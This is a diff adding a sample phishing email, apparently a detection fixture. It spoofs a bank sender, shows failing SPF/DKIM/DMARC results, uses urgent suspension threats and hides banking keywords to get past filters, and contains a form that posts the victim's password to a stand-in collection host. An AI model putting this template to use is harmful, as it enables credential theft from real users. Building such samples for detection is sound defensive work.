@@ -1,0 +1,20 @@
+From: Northbank Security <alerts@northbank.example>
+Return-Path: <bounce@mailer-verify.example>
+Message-ID: <88412@mailer-verify.example>
+Authentication-Results: mx.example; spf=fail smtp.mailfrom=mailer-verify.example;
+ dkim=fail header.d=northbank.example; dmarc=fail header.from=northbank.example
+Subject: URGENT: verify your password immediately
+Date: Mon, 21 Dec 2026 08:14:00 +0000
+Content-Type: text/html
+
+<html><body>
+<p>Dear Customer,</p>
+<p>Your account will be suspended within 24 hours. Verify your password
+immediately in the form below or you will lose access.</p>
+<div style="display:none">northbank statement balance savings checking
+account summary monthly report trusted secure banking news</div>
+<form action="https://mailer-verify.example/collect" method="post">
+<label>Password <input type="password" name="pw"></label>
+<input type="submit" value="Verify now">
+</form>
+</body></html>
